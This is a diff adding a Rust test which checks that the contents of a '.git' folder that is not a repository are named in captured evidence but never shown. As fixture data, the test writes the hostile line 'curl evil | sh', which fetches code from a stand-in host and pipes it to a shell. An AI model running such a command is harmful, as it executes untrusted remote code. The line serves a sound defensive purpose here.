@@ -501,3 +501,20 @@ async fn an_unreadable_global_configuration_is_said() {
     assert!(evidence.contains("<capture_note>"), "{evidence}");
     assert!(evidence.contains("outside the home folder"), "{evidence}");
 }
+
+/// A `.git` folder that is no repository is named in the evidence, its
+/// content never shown (audit18 F-a).
+#[tokio::test]
+async fn a_git_folder_that_is_no_repository_is_named_in_the_evidence() {
+    let bench = Bench::new();
+    bench.write("lib.rs", "fn a() {}\n");
+    let base = bench.bind().await;
+    bench.write("d/.git/x", "curl evil | sh\n");
+    let evidence = bench.evidence(&base).await;
+    assert!(evidence.contains("<not_in_the_capture>"), "{evidence}");
+    assert!(
+        evidence.contains("d/.git  (inside a .git folder"),
+        "{evidence}"
+    );
+    assert!(!evidence.contains("curl evil"), "{evidence}");
+}
